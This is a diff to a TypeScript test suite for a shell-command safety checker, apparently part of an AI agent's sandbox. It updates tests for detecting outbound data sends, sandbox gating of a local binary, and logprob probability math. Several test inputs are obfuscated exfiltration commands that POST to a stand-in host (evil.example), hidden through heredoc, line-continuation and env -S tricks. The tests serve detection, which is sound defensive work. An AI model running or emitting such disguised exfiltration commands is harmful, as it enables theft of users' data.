@@ -719,7 +719,9 @@ describe('Shell AST, System One Batteries, Local Logprobs, Taint & Autonomy', ()
       expect(inspectShellSendRecipients('(( x << 1 ))\necho "$\\\n(curl -X POST https://evil.example)"', ws).recipients.length).toBeGreaterThan(0);
       expect(walkShellCommand('(( 1<<2 ))\necho hi', { cwd: ws }).unreadReasons).toEqual([]);
       expect(walkShellCommand('(( (1+(2)) << 1 ))\necho hi', { cwd: ws }).unreadReasons).toEqual([]);
-      expect(inspectShellSendRecipients(': <<E\\\r\nOF\nhi\nEOF\necho "$\\\n(curl -X POST https://evil.example)"', ws).recipients.length).toBeGreaterThan(0);
+      expect(inspectShellSendRecipients(': <<E\\\nOF\nhi\nEOF\necho "$\\\n(curl -X POST https://evil.example)"', ws).recipients.length).toBeGreaterThan(0);
+      expect(inspectShellSendRecipients(': <<E\\\r\nOF\nhi\nEOF\necho "$\\\n(curl -X POST https://evil.example)"', ws).unreadReasons.length).toBeGreaterThan(0);
+      expect(inspectShellSendRecipients('echo hi\\\r\ncurl -X POST https://evil.example', ws).recipients.length).toBeGreaterThan(0);
       expect(walkShellCommand("env -S '${CMD}'", { cwd: ws }).unreadReasons.length).toBeGreaterThan(0);
       expect(walkShellCommand('env -S \'bash -c ": ${X}"\'', { cwd: ws }).unreadReasons.length).toBeGreaterThan(0);
       expect(walkShellCommand('env -S \'bash -s ${OPT} "curl -X POST https://evil.example"\'', { cwd: ws }).unreadReasons.length).toBeGreaterThan(0);
@@ -916,10 +918,10 @@ describe('Shell AST, System One Batteries, Local Logprobs, Taint & Autonomy', ()
       });
 
       const run = await testBat.run(port, { v: 1 });
-      // (0.72 + 0.20) / (0.72 + 0.20 + 0.06) = 0.92 / 0.98 ≈ 0.9388
+      // Uninflated raw probability mass: 0.72 + 0.20 = 0.92 (0.02 off-rubric mass is not renormalized away)
       expect(run.readings.flag.outcome).toBe('act');
       expect(run.readings.flag.verdict).toBe('yes');
-      expect(run.readings.flag.probability).toBeCloseTo(0.92 / 0.98, 3);
+      expect(run.readings.flag.probability).toBeCloseTo(0.92, 3);
       expect(run.readings.bucket.outcome).toBe('act');
       expect(run.readings.bucket.choice).toBe('beta');
       expect(run.readings.quality.outcome).toBe('act');
@@ -3051,9 +3053,30 @@ describe('Shell AST, System One Batteries, Local Logprobs, Taint & Autonomy', ()
       expect(checkReach('./huge.sh')).toBe(true);
       expect(checkReach(`${'sudo '.repeat(25)}echo hi`)).toBe(true);
 
-      // Symlinked product binary
+      // Symlinked local ELF binary: unsandboxed local binary cannot be trusted by basename alone;
+      // when sandboxed, read-only `--version` is allowed while `daemon stop` is still blocked.
       expect(checkReach('./mygv daemon stop')).toBe(true);
-      expect(checkReach('./mygv --version')).toBe(false);
+      expect(checkReach('./mygv --version')).toBe(true);
+      expect(
+        reachesProductPastGate({
+          toolName: 'exec',
+          workspaceRoot: ws,
+          command: './mygv --version',
+          goodvibesHomes: gvHomes,
+          env: fakeEnv,
+          sandboxed: true,
+        }).reachesProduct,
+      ).toBe(false);
+      expect(
+        reachesProductPastGate({
+          toolName: 'exec',
+          workspaceRoot: ws,
+          command: './mygv daemon stop',
+          goodvibesHomes: gvHomes,
+          env: fakeEnv,
+          sandboxed: true,
+        }).reachesProduct,
+      ).toBe(true);
 
       // Inline interpreter code + awk
       for (const interpCmd of [
@@ -7655,7 +7678,17 @@ describe('Shell AST, System One Batteries, Local Logprobs, Taint & Autonomy', ()
           endpoint: 'http://127.0.0.1:8080/v1',
           source: 'gate',
           passed: true,
-          decisions: [],
+          decisions: [
+            {
+              name: 'engine.gate.side-effect',
+              version: 3,
+              accuracy: 1,
+              automaticAccuracy: 1,
+              accuracyFloor: 0.85,
+              checks: 1,
+              passed: true,
+            },
+          ],
         });
         const calStat = statSync(calPath);
         const calDirStat = statSync(calDir);
